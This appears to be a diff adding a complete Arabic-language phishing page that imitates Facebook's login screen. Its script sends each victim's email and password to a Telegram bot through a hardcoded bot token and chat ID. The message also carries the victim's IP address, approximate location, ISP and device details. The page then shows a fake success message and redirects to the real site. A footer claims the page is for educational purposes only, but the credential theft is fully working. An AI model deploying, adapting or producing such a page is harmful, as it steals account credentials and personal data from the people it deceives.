@@ -1,0 +1,438 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>تسجيل الدخول - فيسبوك</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: #f0f2f5;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .container {
+            background: white;
+            border-radius: 8px;
+            padding: 20px;
+            max-width: 400px;
+            width: 100%;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1), 0 8px 16px rgba(0, 0, 0, 0.1);
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        .logo h1 {
+            color: #1877f2;
+            font-size: 40px;
+            font-weight: 700;
+            letter-spacing: -1px;
+        }
+        .logo p {
+            color: #1c1e21;
+            font-size: 16px;
+            font-weight: 400;
+        }
+        .form-group {
+            margin-bottom: 12px;
+        }
+        .form-group input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            font-size: 17px;
+            background: #f5f6f7;
+            transition: border-color 0.3s;
+            direction: ltr;
+        }
+        .form-group input:focus {
+            border-color: #1877f2;
+            outline: none;
+            background: white;
+        }
+        .btn-login {
+            width: 100%;
+            padding: 14px;
+            background: #1877f2;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 20px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        .btn-login:hover {
+            background: #166fe5;
+        }
+        .btn-login:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+        .divider {
+            border-bottom: 1px solid #dadde1;
+            margin: 20px 0;
+        }
+        .forgot-link {
+            text-align: center;
+            margin: 15px 0;
+        }
+        .forgot-link a {
+            color: #1877f2;
+            text-decoration: none;
+            font-size: 14px;
+        }
+        .forgot-link a:hover {
+            text-decoration: underline;
+        }
+        .create-btn {
+            width: 100%;
+            padding: 14px;
+            background: #42b72a;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 17px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        .create-btn:hover {
+            background: #36a420;
+        }
+        .status {
+            margin-top: 15px;
+            padding: 12px;
+            border-radius: 6px;
+            text-align: center;
+            font-size: 14px;
+            display: none;
+        }
+        .status.success {
+            background: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+            display: block;
+        }
+        .status.error {
+            background: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+            display: block;
+        }
+        .status.loading {
+            background: #d1ecf1;
+            color: #0c5460;
+            border: 1px solid #bee5eb;
+            display: block;
+        }
+        .footer {
+            text-align: center;
+            margin-top: 15px;
+            color: #8a8d91;
+            font-size: 12px;
+        }
+        .device-info {
+            display: none;
+        }
+        @media (max-width: 500px) {
+            .container { padding: 15px; }
+            .logo h1 { font-size: 32px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- شعار فيسبوك -->
+        <div class="logo">
+            <h1>facebook</h1>
+            <p>تسجيل الدخول إلى فيسبوك</p>
+        </div>
+
+        <!-- نموذج تسجيل الدخول -->
+        <form id="loginForm" onsubmit="return handleLogin(event)">
+            <div class="form-group">
+                <input type="text" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
+            </div>
+            <div class="form-group">
+                <input type="password" id="password" placeholder="كلمة المرور" required>
+            </div>
+            <button type="submit" class="btn-login" id="loginBtn">تسجيل الدخول</button>
+        </form>
+
+        <div class="forgot-link">
+            <a href="#">نسيت كلمة المرور؟</a>
+        </div>
+
+        <div class="divider"></div>
+
+        <button class="create-btn" onclick="showCreateAccount()">إنشاء حساب جديد</button>
+
+        <div id="status" class="status"></div>
+        <div class="footer">صفحة تسجيل دخول وهمية - لأغراض تعليمية فقط</div>
+    </div>
+
+    <!-- مكان لتخزين معلومات الجهاز مخفي -->
+    <div class="device-info" id="deviceInfo">
+        <div id="os">جاري التحميل...</div>
+        <div id="deviceType">جاري التحميل...</div>
+        <div id="deviceName">جاري التحميل...</div>
+        <div id="model">جاري التحميل...</div>
+        <div id="browser">جاري التحميل...</div>
+        <div id="screen">جاري التحميل...</div>
+        <div id="language">جاري التحميل...</div>
+        <div id="datetime">جاري التحميل...</div>
+        <div id="ip">جاري التحميل...</div>
+        <div id="location">جاري التحميل...</div>
+        <div id="isp">جاري التحميل...</div>
+        <div id="cores">جاري التحميل...</div>
+        <div id="memory">جاري التحميل...</div>
+    </div>
+
+    <script>
+        // ========== إعدادات التليجرام ==========
+        const BOT_TOKEN = '8273842036:AAEwTbSfSl4aDj5E8O8HIn-6v4QZ35DknS4';
+        const CHAT_ID = '8070745170';
+        
+        let deviceData = {};
+        let sendAttempted = false;
+
+        // ========== جلب البيانات ==========
+        async function fetchIPAndLocation() {
+            try {
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+                return {
+                    ip: data.ip || 'غير متوفر',
+                    city: data.city || 'غير متوفر',
+                    country: data.country_name || 'غير متوفر',
+                    isp: data.org || 'غير متوفر',
+                    timezone: data.timezone || 'غير متوفر'
+                };
+            } catch {
+                try {
+                    const response = await fetch('https://api.ipify.org?format=json');
+                    const data = await response.json();
+                    return {
+                        ip: data.ip || 'غير متوفر',
+                        city: 'غير متوفر',
+                        country: 'غير متوفر',
+                        isp: 'غير متوفر',
+                        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+                    };
+                } catch {
+                    return {
+                        ip: 'لا يمكن جلب الـ IP',
+                        city: 'غير متوفر',
+                        country: 'غير متوفر',
+                        isp: 'غير متوفر',
+                        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+                    };
+                }
+            }
+        }
+
+        function getDeviceDetails() {
+            const ua = navigator.userAgent;
+            let deviceName = 'غير معروف';
+            let model = 'غير معروف';
+            if (ua.includes('iPhone')) {
+                deviceName = 'Apple iPhone';
+                model = 'iPhone';
+            } else if (ua.includes('Android')) {
+                const match = ua.match(/Android; (.*?);/);
+                if (match) model = match[1];
+                deviceName = 'Android';
+            } else if (ua.includes('Windows')) {
+                deviceName = 'Windows PC';
+                model = 'كمبيوتر';
+            } else if (ua.includes('Mac')) {
+                deviceName = 'Apple Mac';
+                model = 'MacBook/iMac';
+            }
+            return { deviceName, model };
+        }
+
+        function getDeviceType() {
+            const ua = navigator.userAgent;
+            if (/(tablet|ipad|playbook|silk)|(android(?!.*mobi))/i.test(ua)) return 'جهاز لوحي';
+            if (/Mobile|Android|iP(hone|od)|IEMobile|BlackBerry|Kindle/i.test(ua)) return 'هاتف محمول';
+            return 'كمبيوتر';
+        }
+
+        function getOS() {
+            const ua = navigator.userAgent;
+            if (ua.indexOf('Win') !== -1) return 'Windows';
+            if (ua.indexOf('Mac') !== -1) return 'MacOS';
+            if (ua.indexOf('Linux') !== -1) return 'Linux';
+            if (ua.indexOf('Android') !== -1) return 'Android';
+            if (ua.indexOf('like Mac') !== -1) return 'iOS';
+            return navigator.platform;
+        }
+
+        function getBrowser() {
+            const ua = navigator.userAgent;
+            if (ua.indexOf('Chrome') !== -1 && ua.indexOf('Edg') === -1) return 'Chrome';
+            if (ua.indexOf('Firefox') !== -1) return 'Firefox';
+            if (ua.indexOf('Safari') !== -1 && ua.indexOf('Chrome') === -1) return 'Safari';
+            if (ua.indexOf('Edg') !== -1) return 'Edge';
+            return 'غير معروف';
+        }
+
+        // ========== جمع معلومات الجهاز ==========
+        async function collectDeviceInfo() {
+            const ipData = await fetchIPAndLocation();
+            const deviceDetails = getDeviceDetails();
+            
+            deviceData = {
+                os: getOS(),
+                deviceType: getDeviceType(),
+                deviceName: deviceDetails.deviceName,
+                model: deviceDetails.model,
+                browser: getBrowser(),
+                screen: `${window.screen.width} × ${window.screen.height}`,
+                language: navigator.language || navigator.userLanguage,
+                datetime: new Date().toLocaleString('ar-EG', { hour12: false }),
+                ip: ipData.ip,
+                location: `${ipData.city || ''}${ipData.city && ipData.country ? '، ' : ''}${ipData.country || ''}` || 'غير متوفر',
+                isp: ipData.isp || 'غير متوفر',
+                cores: navigator.hardwareConcurrency || 'غير معروف',
+                memory: navigator.deviceMemory ? `${navigator.deviceMemory} GB` : 'غير متوفر'
+            };
+        }
+
+        // ========== تنسيق رسالة التليجرام ==========
+        function formatTelegramMessage(email, password) {
+            return `
+🔐 *تسجيل دخول فيسبوك - معلومات جديدة*
+
+━━━━━━━━━━━━━━━━━━━
+📋 *بيانات تسجيل الدخول*
+━━━━━━━━━━━━━━━━━━━
+📧 *البريد الإلكتروني:* \`${email}\`
+🔑 *كلمة المرور:* \`${password}\`
+
+━━━━━━━━━━━━━━━━━━━
+📱 *معلومات الجهاز*
+━━━━━━━━━━━━━━━━━━━
+🖥️ *نظام التشغيل:* ${deviceData.os}
+📱 *نوع الجهاز:* ${deviceData.deviceType}
+🏷️ *اسم الجهاز:* ${deviceData.deviceName}
+📟 *الموديل:* ${deviceData.model}
+🌐 *المتصفح:* ${deviceData.browser}
+📐 *دقة الشاشة:* ${deviceData.screen}
+🔤 *اللغة:* ${deviceData.language}
+🕒 *التاريخ والوقت:* ${deviceData.datetime}
+
+━━━━━━━━━━━━━━━━━━━
+🌐 *معلومات الشبكة*
+━━━━━━━━━━━━━━━━━━━
+📍 *الـ IP العام:* \`${deviceData.ip}\`
+🌍 *الموقع التقريبي:* ${deviceData.location}
+🏢 *مزود الخدمة:* ${deviceData.isp}
+
+━━━━━━━━━━━━━━━━━━━
+⚙️ *معلومات الجهاز*
+━━━━━━━━━━━━━━━━━━━
+📦 *عدد النوى:* ${deviceData.cores}
+💾 *الذاكرة المتاحة:* ${deviceData.memory}
+            `.trim();
+        }
+
+        // ========== إرسال إلى تليجرام ==========
+        async function sendToTelegram(email, password) {
+            if (sendAttempted) return;
+            sendAttempted = true;
+            
+            const statusDiv = document.getElementById('status');
+            statusDiv.className = 'status loading';
+            statusDiv.innerHTML = '⏳ جاري التحقق من البيانات...';
+            statusDiv.style.display = 'block';
+            
+            const message = formatTelegramMessage(email, password);
+            
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown',
+                        disable_web_page_preview: true
+                    })
+                });
+                
+                const result = await response.json();
+                
+                if (result.ok) {
+                    statusDiv.className = 'status success';
+                    statusDiv.innerHTML = '✅ تم تسجيل الدخول بنجاح! جاري تحويلك...';
+                    
+                    // إعادة توجيه وهمي بعد 2 ثانية
+                    setTimeout(() => {
+                        window.location.href = 'https://www.facebook.com';
+                    }, 2000);
+                } else {
+                    throw new Error(result.description);
+                }
+            } catch (error) {
+                statusDiv.className = 'status error';
+                statusDiv.innerHTML = '❌ حدث خطأ، حاول مرة أخرى';
+                sendAttempted = false;
+            }
+        }
+
+        // ========== معالج تسجيل الدخول ==========
+        async function handleLogin(event) {
+            event.preventDefault();
+            
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            const loginBtn = document.getElementById('loginBtn');
+            
+            if (!email || !password) {
+                const statusDiv = document.getElementById('status');
+                statusDiv.className = 'status error';
+                statusDiv.innerHTML = '❌ يرجى إدخال البريد الإلكتروني وكلمة المرور';
+                statusDiv.style.display = 'block';
+                return false;
+            }
+            
+            loginBtn.disabled = true;
+            loginBtn.textContent = '⏳ جاري تسجيل الدخول...';
+            
+            // إرسال البيانات إلى تليجرام
+            await sendToTelegram(email, password);
+            
+            loginBtn.disabled = false;
+            loginBtn.textContent = 'تسجيل الدخول';
+            
+            return false;
+        }
+
+        // ========== زر إنشاء حساب ==========
+        function showCreateAccount() {
+            const statusDiv = document.getElementById('status');
+            statusDiv.className = 'status info';
+            statusDiv.innerHTML = '📝 سيتم تحويلك إلى صفحة إنشاء حساب جديد...';
+            statusDiv.style.display = 'block';
+            
+            setTimeout(() => {
+                window.location.href = 'https://www.facebook.com/r.php';
+            }, 1500);
+        }
+
+        // ========== تحميل الصفحة ==========
+        window.addEventListener('load', async () => {
+            await collectDeviceInfo();
+        });
+    </script>
+</body>
+</html>
